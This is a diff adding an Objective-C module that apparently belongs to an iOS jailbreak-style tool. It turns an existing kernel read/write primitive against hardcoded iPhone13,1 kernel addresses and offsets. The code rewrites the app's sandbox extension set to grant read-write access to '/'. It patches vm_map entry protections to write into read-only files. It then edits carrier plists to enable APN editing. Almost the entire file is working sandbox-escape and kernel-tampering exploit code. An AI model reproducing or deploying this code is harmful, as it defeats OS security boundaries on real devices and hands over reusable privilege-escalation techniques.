@@ -1,0 +1,485 @@
+#import "apn_enable.h"
+#import "krw.h"
+
+#import <sys/mman.h>
+#import <sys/stat.h>
+#import <fcntl.h>
+#import <unistd.h>
+#import <errno.h>
+#import <string.h>
+#import <stdarg.h>
+
+#pragma mark - Kernel R/W helpers
+
+static uint64_t gAPNSlide = 0;
+static uint64_t gAPNProc = 0;
+static int gAPNEscaped = 0;
+
+// iPhone13,1 / 24A446 kernel static addresses
+static const uint64_t kAPNAllprocStatic = 0xfffffff00ad34580ULL; // allproc
+
+// iPhone13,1 / 24A446 struct field offsets (from lara-f2 signed profile)
+#define APN_OFF_PROC_PROC_RO     0x18
+#define APN_OFF_PROC_RO_UCRED    0x30
+#define APN_OFF_UCRED_CR_LABEL   0x78
+#define APN_OFF_LABEL_SANDBOX    0x10
+#define APN_OFF_SANDBOX_EXT_SET  0x10
+#define APN_OFF_EXT_DATA         0x40
+#define APN_OFF_EXT_DATALEN      0x48
+#define APN_OFF_TASK_MAP         0x28
+#define APN_OFF_PROC_TASK_OFF    0x768 // sizeof(struct proc)
+
+static void APNLog(void (^ _Nullable logger)(NSString *), NSString *fmt, ...)
+{
+    va_list ap;
+    va_start(ap, fmt);
+    NSString *line = [[NSString alloc] initWithFormat:fmt arguments:ap];
+    va_end(ap);
+    NSLog(@"[apn] %@", line);
+    if (logger) logger(line);
+}
+
+// 39-bit kernel VA normalization (lara profile: va_mask 0x7fffffffff,
+// sign_bit 0x4000000000, sign_extend_mask 0xffffff8000000000).
+static uint64_t APNNormalize(uint64_t raw)
+{
+    if (!raw) return 0;
+    const uint64_t mask = 0x7FFFFFFFFFULL;
+    const uint64_t sign = 0x4000000000ULL;
+    const uint64_t ext  = 0xFFFFFF8000000000ULL;
+    uint64_t v = raw & mask;
+    if (v & sign) v |= ext;
+    return v;
+}
+
+static BOOL APNIsKernelPtr(uint64_t v)
+{
+    uint64_t c = APNNormalize(v);
+    return c >= 0xFFFFFF8000000000ULL && c < 0xFFFFFFFF00000000ULL;
+}
+
+static BOOL APNRead64(uint64_t addr, uint64_t *out)
+{
+    uint64_t v = 0;
+    for (int i = 0; i < 3; i++) {
+        if (krw_kreadbuf(addr, &v, 8) == KRWStatusOK) {
+            if (out) *out = v;
+            return YES;
+        }
+        usleep(2000);
+    }
+    return NO;
+}
+
+static uint64_t APNRead64Raw(uint64_t addr)
+{
+    uint64_t v = 0;
+    APNRead64(addr, &v);
+    return v;
+}
+
+static uint64_t APNReadPtr(uint64_t addr)
+{
+    return APNNormalize(APNRead64Raw(addr));
+}
+
+static BOOL APNRead32(uint64_t addr, uint32_t *out)
+{
+    uint32_t v = 0;
+    if (krw_kreadbuf(addr, &v, 4) != KRWStatusOK) return NO;
+    if (out) *out = v;
+    return YES;
+}
+
+static BOOL APNWrite64(uint64_t addr, uint64_t v)
+{
+    return krw_kwritebuf(addr, &v, 8) == KRWStatusOK;
+}
+
+static uint32_t APNRead32Raw(uint64_t addr)
+{
+    uint32_t v = 0;
+    APNRead32(addr, &v);
+    return v;
+}
+
+#pragma mark - Process / task lookup
+
+static uint64_t APNFindSelfProc(pid_t pid)
+{
+    uint64_t allproc = kAPNAllprocStatic + gAPNSlide;
+    uint64_t cur = APNReadPtr(allproc);
+    for (int i = 0; i < 4096 && APNIsKernelPtr(cur); i++) {
+        uint32_t p = APNRead32Raw(cur + 0x60);
+        if (p == (uint32_t)pid) return cur;
+        uint64_t next = APNReadPtr(cur);
+        if (!APNIsKernelPtr(next) || next == cur || next == allproc) break;
+        cur = next;
+    }
+    return 0;
+}
+
+static uint64_t APNTaskForProc(uint64_t proc)
+{
+    if (!APNIsKernelPtr(proc)) return 0;
+    uint64_t procRo = APNReadPtr(proc + APN_OFF_PROC_PROC_RO);
+    if (APNIsKernelPtr(procRo)) {
+        uint64_t task = APNReadPtr(procRo + 0x8);
+        if (APNIsKernelPtr(task)) return task;
+    }
+    return APNReadPtr(proc + APN_OFF_PROC_TASK_OFF);
+}
+
+#pragma mark - Sandbox extension escape
+
+int apn_sandbox_escape(void (^ _Nullable logger)(NSString *line))
+{
+    if (gAPNEscaped) return 0;
+
+    KRWInfo info = krw_info();
+    gAPNSlide = info.kernelSlide;
+    if (!gAPNSlide) {
+        APNLog(logger, @"kernel slide is zero; krw_init not ready");
+        return -1;
+    }
+
+    uint64_t proc = APNFindSelfProc(getpid());
+    if (!APNIsKernelPtr(proc)) {
+        APNLog(logger, @"self proc not found in allproc (pid=%d)", getpid());
+        return -1;
+    }
+    gAPNProc = proc;
+    APNLog(logger, @"self proc=%#llx", proc);
+
+    uint64_t proc_ro = APNReadPtr(proc + APN_OFF_PROC_PROC_RO);
+    if (!APNIsKernelPtr(proc_ro)) {
+        APNLog(logger, @"proc_ro invalid %#llx", proc_ro);
+        return -1;
+    }
+    uint64_t ucred = APNReadPtr(proc_ro + APN_OFF_PROC_RO_UCRED);
+    if (!APNIsKernelPtr(ucred)) {
+        APNLog(logger, @"ucred invalid %#llx", ucred);
+        return -1;
+    }
+    uint64_t label = APNReadPtr(ucred + APN_OFF_UCRED_CR_LABEL);
+    uint64_t sandbox = APNIsKernelPtr(label) ?
+        APNReadPtr(label + APN_OFF_LABEL_SANDBOX) : 0;
+    uint64_t ext_set = APNIsKernelPtr(sandbox) ?
+        APNReadPtr(sandbox + APN_OFF_SANDBOX_EXT_SET) : 0;
+    APNLog(logger, @"proc_ro=%#llx ucred=%#llx label=%#llx sandbox=%#llx ext_set=%#llx",
+           proc_ro, ucred, label, sandbox, ext_set);
+    if (!APNIsKernelPtr(ext_set)) {
+        APNLog(logger, @"ext_set invalid");
+        return -1;
+    }
+
+    // Option B: take one class node from bucket 4 (read class) with a long
+    // enough extension path buffer, restore it to read-write class and move it
+    // into bucket 0, then point its path at "/".
+    uint64_t prev = 0;
+    uint64_t hdr = APNNormalize(APNRead64Raw(ext_set + 4 * 8));
+    int guard = 0;
+    while (APNIsKernelPtr(hdr) && guard++ < 64) {
+        uint64_t ext = APNReadPtr(hdr + 0x08);
+        if (APNIsKernelPtr(ext)) {
+            uint64_t data = APNRead64Raw(ext + APN_OFF_EXT_DATA);
+            uint64_t dl = APNRead64Raw(ext + APN_OFF_EXT_DATALEN);
+            if (APNIsKernelPtr(data) && dl >= 0x41) break;
+        }
+        prev = hdr;
+        hdr = APNReadPtr(hdr + 0x00);
+    }
+    if (!APNIsKernelPtr(hdr)) {
+        APNLog(logger, @"no suitable class node in bucket 4");
+        return -1;
+    }
+
+    uint64_t ext_raw = 0, data = 0, dl = 0;
+    if (!APNRead64(hdr + 0x08, &ext_raw)) return -1;
+    uint64_t ext = APNNormalize(ext_raw);
+    if (!APNIsKernelPtr(ext)) return -1;
+    if (!APNRead64(ext + APN_OFF_EXT_DATA, &data) || !APNIsKernelPtr(data)) {
+        APNLog(logger, @"chosen ext data invalid %#llx", data);
+        return -1;
+    }
+    if (!APNRead64(ext + APN_OFF_EXT_DATALEN, &dl) || dl < 0x41) {
+        APNLog(logger, @"chosen ext len invalid %#llx (need >= 0x41)", dl);
+        return -1;
+    }
+    uint64_t classPtr = data + 0x20;
+    if (!APNIsKernelPtr(classPtr)) return -1;
+
+    uint64_t oldClassPtr = APNRead64Raw(hdr + 0x10);
+    if (!APNIsKernelPtr(oldClassPtr)) {
+        APNLog(logger, @"old class ptr invalid %#llx", oldClassPtr);
+        return -1;
+    }
+    APNLog(logger, @"chosen hdr=%#llx ext=%#llx data=%#llx len=%#llx oldClass=%#llx",
+           hdr, ext, data, dl, oldClassPtr);
+
+    const char *rw = "com.apple.app-sandbox.read-write";
+    uint8_t cls[33];
+    memset(cls, 0, sizeof(cls));
+    memcpy(cls, rw, strlen(rw));
+    for (int q = 0; q < 4; q++) {
+        uint64_t v = 0;
+        memcpy(&v, cls + q * 8, 8);
+        if (!APNWrite64(classPtr + (uint64_t)q * 8, v)) {
+            APNLog(logger, @"class string write failed q=%d", q);
+            return -1;
+        }
+    }
+    uint64_t tail = APNRead64Raw(classPtr + 32);
+    tail &= ~0xFFULL;
+    if (!APNWrite64(classPtr + 32, tail)) {
+        APNLog(logger, @"class tail write failed");
+        return -1;
+    }
+
+    if (!APNWrite64(hdr + 0x10, classPtr)) {
+        APNLog(logger, @"hdr class ptr write failed; restoring");
+        APNWrite64(hdr + 0x10, oldClassPtr);
+        return -1;
+    }
+    if (APNRead64Raw(hdr + 0x10) != classPtr) {
+        APNLog(logger, @"hdr class ptr verify failed; restoring");
+        APNWrite64(hdr + 0x10, oldClassPtr);
+        return -1;
+    }
+
+    uint64_t next = APNReadPtr(hdr + 0x00);
+    if (prev) {
+        if (!APNWrite64(prev + 0x00, next)) {
+            APNLog(logger, @"bucket unlink write failed");
+            return -1;
+        }
+    } else {
+        if (!APNWrite64(ext_set + 4 * 8, next)) {
+            APNLog(logger, @"bucket head write failed");
+            return -1;
+        }
+    }
+    uint64_t newhead = APNReadPtr(ext_set + 0 * 8);
+    if (!APNWrite64(hdr + 0x00, newhead)) return -1;
+    if (!APNWrite64(ext_set + 0 * 8, hdr)) return -1;
+
+    uint8_t pbuf[8] = {'/', 0, 0, 0, 0, 0, 0, 0};
+    if (krw_kwritebuf(data, pbuf, 8) != KRWStatusOK) return -1;
+    if (!APNWrite64(ext + APN_OFF_EXT_DATALEN, 1)) return -1;
+
+    // Verify with a real filesystem write outside the app container.
+    NSString *probe = [NSString stringWithFormat:@"/var/mobile/.apn_probe_%d", getpid()];
+    int fd = open(probe.fileSystemRepresentation,
+                  O_WRONLY | O_CREAT | O_TRUNC, 0644);
+    if (fd < 0) {
+        APNLog(logger, @"sandbox escape verify open failed errno=%d (%s)",
+               errno, strerror(errno));
+        return -1;
+    }
+    close(fd);
+    unlink(probe.fileSystemRepresentation);
+    gAPNEscaped = 1;
+    APNLog(logger, @"sandbox escape ready (file write outside container verified)");
+    return 0;
+}
+
+#pragma mark - Carrier plist patching
+
+// Optional fallback used only when the direct write fails (read-only file):
+// open O_RDONLY, mmap MAP_SHARED, patch our vm_map_entry prot to RW through
+// kernel R/W, then memcpy into the mapping (the same trick lara's VFS uses).
+static BOOL APNPatchEntryProt(uint64_t entry)
+{
+    uint32_t flags = 0;
+    if (!APNRead32(entry + 0x38, &flags)) return NO;
+    uint32_t nf = flags;
+    nf = (nf & ~0x70u) | (3u << 4);
+    nf = (nf & ~0xF00u) | (3u << 8);
+    if (nf == flags) return YES;
+    return krw_kwritebuf(entry + 0x38, &nf, 4) == KRWStatusOK;
+}
+
+static uint64_t APNFindMapEntry(uint64_t vmMap, uint64_t uaddr)
+{
+    for (int k = 0; k < 2; k++) {
+        uint64_t entry = APNReadPtr(vmMap + (uint64_t)k * 8);
+        for (int i = 0; i < 20000 && APNIsKernelPtr(entry); i++) {
+            uint64_t start = APNRead64Raw(entry + 0x10);
+            uint64_t end = APNRead64Raw(entry + 0x18);
+            if (uaddr >= start && uaddr < end) return entry;
+            uint64_t next = APNReadPtr(entry + 0x8);
+            if (!APNIsKernelPtr(next) || next == entry) break;
+            entry = next;
+        }
+    }
+    return 0;
+}
+
+static BOOL APNWriteFileViaMapping(NSString *path, NSData *out,
+                                   void (^ _Nullable logger)(NSString *))
+{
+    int fd = open(path.fileSystemRepresentation, O_RDONLY);
+    if (fd < 0) {
+        APNLog(logger, @"map fallback: open read failed errno=%d", errno);
+        return NO;
+    }
+    struct stat st;
+    if (fstat(fd, &st) != 0 || st.st_size < 0) { close(fd); return NO; }
+    size_t size = (size_t)st.st_size;
+    if (out.length > size) {
+        APNLog(logger, @"map fallback: new plist (%lu) larger than file (%zu)",
+               (unsigned long)out.length, size);
+        close(fd);
+        return NO;
+    }
+    void *map = mmap(NULL, size ? size : 1, PROT_READ, MAP_SHARED, fd, 0);
+    if (map == MAP_FAILED) {
+        APNLog(logger, @"map fallback: mmap failed errno=%d", errno);
+        close(fd);
+        return NO;
+    }
+    uint64_t task = APNTaskForProc(gAPNProc);
+    uint64_t vmMap = task ? APNReadPtr(task + APN_OFF_TASK_MAP) : 0;
+    uint64_t entry = APNIsKernelPtr(vmMap) ?
+        APNFindMapEntry(vmMap, (uint64_t)map) : 0;
+    BOOL ok = entry && APNPatchEntryProt(entry);
+    if (ok) {
+        memcpy(map, out.bytes, out.length);
+        if (size > out.length)
+            memset((uint8_t *)map + out.length, 0, size - out.length);
+    } else {
+        APNLog(logger, @"map fallback: vm_map entry not found (vmMap=%#llx map=%p)",
+               vmMap, map);
+    }
+    munmap(map, size);
+    close(fd);
+    return ok;
+}
+
+static BOOL APNPatchPlistFile(NSString *path, void (^ _Nullable logger)(NSString *))
+{
+    NSFileManager *fm = NSFileManager.defaultManager;
+    if (![fm fileExistsAtPath:path]) {
+        APNLog(logger, @"skip (not found): %@", path);
+        return NO;
+    }
+    NSError *err = nil;
+    NSData *data = [NSData dataWithContentsOfFile:path options:0 error:&err];
+    if (!data) {
+        APNLog(logger, @"read failed %@: %@", path, err.localizedDescription ?: @"?");
+        return NO;
+    }
+    @try {
+        id obj = [NSPropertyListSerialization propertyListWithData:data
+            options:NSPropertyListMutableContainersAndLeaves format:NULL error:&err];
+        if (![obj isKindOfClass:NSDictionary.class]) {
+            APNLog(logger, @"not a plist dictionary, skipped: %@", path.lastPathComponent);
+            return NO;
+        }
+        NSMutableDictionary *dict = [obj isKindOfClass:NSMutableDictionary.class]
+            ? obj : [obj mutableCopy];
+        id oldEdge = dict[@"AllowEDGEEditing"];
+        id oldAttach = dict[@"AllowAttachAPNEditing"];
+        dict[@"AllowEDGEEditing"] = @YES;
+        dict[@"AllowAttachAPNEditing"] = @YES;
+        [dict removeObjectForKey:@"MyAccountURLTitle"];
+        [dict removeObjectForKey:@"MyAccountURL"];
+        [dict removeObjectForKey:@"CarrierBookmarks"];
+
+        NSData *out = [NSPropertyListSerialization dataWithPropertyList:dict
+            format:NSPropertyListBinaryFormat_v1_0 options:0 error:&err];
+        if (!out) {
+            APNLog(logger, @"serialize failed %@: %@", path,
+                   err.localizedDescription ?: @"?");
+            return NO;
+        }
+
+        BOOL wrote = NO;
+        int fd = open(path.fileSystemRepresentation, O_WRONLY | O_TRUNC);
+        if (fd >= 0) {
+            const uint8_t *p = out.bytes;
+            size_t left = out.length;
+            wrote = YES;
+            while (left) {
+                ssize_t n = write(fd, p, left);
+                if (n <= 0) { wrote = NO; break; }
+                p += n;
+                left -= (size_t)n;
+            }
+            close(fd);
+        } else {
+            APNLog(logger, @"direct write open failed errno=%d (%s): %@",
+                   errno, strerror(errno), path.lastPathComponent);
+        }
+        if (!wrote) {
+            if (!APNWriteFileViaMapping(path, out, logger)) {
+                APNLog(logger, @"write failed: %@", path);
+                return NO;
+            }
+        }
+
+        NSData *back = [NSData dataWithContentsOfFile:path];
+        id verify = back ? [NSPropertyListSerialization propertyListWithData:back
+            options:0 format:NULL error:NULL] : nil;
+        BOOL ok = [verify isKindOfClass:NSDictionary.class] &&
+            [verify[@"AllowEDGEEditing"] boolValue] &&
+            [verify[@"AllowAttachAPNEditing"] boolValue] &&
+            verify[@"MyAccountURLTitle"] == nil;
+        APNLog(logger, @"patched %@: EDGE %@->%@ attach %@->%@ verify=%d",
+               path.lastPathComponent, oldEdge, dict[@"AllowEDGEEditing"],
+               oldAttach, dict[@"AllowAttachAPNEditing"], ok);
+        return ok;
+    } @catch (NSException *ex) {
+        APNLog(logger, @"exception on %@: %@", path, ex.description);
+        return NO;
+    }
+}
+
+static void APNAddBundleCarrierPlists(NSMutableArray<NSString *> *paths,
+                                      NSString *root)
+{
+    NSFileManager *fm = NSFileManager.defaultManager;
+    NSArray<NSString *> *items = [fm contentsOfDirectoryAtPath:root error:NULL];
+    for (NSString *name in items) {
+        NSString *dir = [root stringByAppendingPathComponent:name];
+        BOOL isDir = NO;
+        if (![fm fileExistsAtPath:dir isDirectory:&isDir] || !isDir) continue;
+        if (![name hasSuffix:@".bundle"]) continue;
+        NSString *plist = [dir stringByAppendingPathComponent:@"carrier.plist"];
+        if ([fm fileExistsAtPath:plist]) [paths addObject:plist];
+    }
+}
+
+int apn_enable_run(void (^ _Nullable logger)(NSString *line))
+{
+    APNLog(logger, @"APN enabler start (pid=%d)", getpid());
+    if (apn_sandbox_escape(logger) != 0) {
+        APNLog(logger, @"sandbox escape failed");
+        return -1;
+    }
+
+    NSMutableArray<NSString *> *paths = [NSMutableArray arrayWithArray:@[
+        @"/var/mobile/Library/Carrier Bundles/Library/Preferences/com.apple.carrier_1.plist",
+        @"/var/mobile/Library/Carrier Bundles/Library/Preferences/com.apple.carrier_2.plist",
+        @"/var/mobile/Library/Carrier Bundles/Library/Preferences/com.apple.carrier.plist",
+        @"/var/mobile/Library/Carrier Bundles/Library/Preferences/com.apple.carrier.default.plist",
+        @"/var/mobile/Library/Preferences/com.apple.carrier_1.plist",
+        @"/var/mobile/Library/Preferences/com.apple.carrier_2.plist",
+        @"/var/mobile/Library/Preferences/com.apple.carrier.plist",
+    ]];
+    APNAddBundleCarrierPlists(paths,
+        @"/var/mobile/Library/Carrier Bundles/iPhone");
+    APNAddBundleCarrierPlists(paths,
+        @"/var/mobile/Library/Carrier Bundles/Overlay");
+
+    int patched = 0;
+    int skipped = 0;
+    for (NSString *path in paths) {
+        BOOL exists = [NSFileManager.defaultManager fileExistsAtPath:path];
+        if (!exists) { skipped++; continue; }
+        if (APNPatchPlistFile(path, logger)) patched++;
+    }
+    APNLog(logger, @"APN enabler done: patched=%d candidates=%lu",
+           patched, (unsigned long)paths.count);
+    return patched > 0 ? 0 : -1;
+}
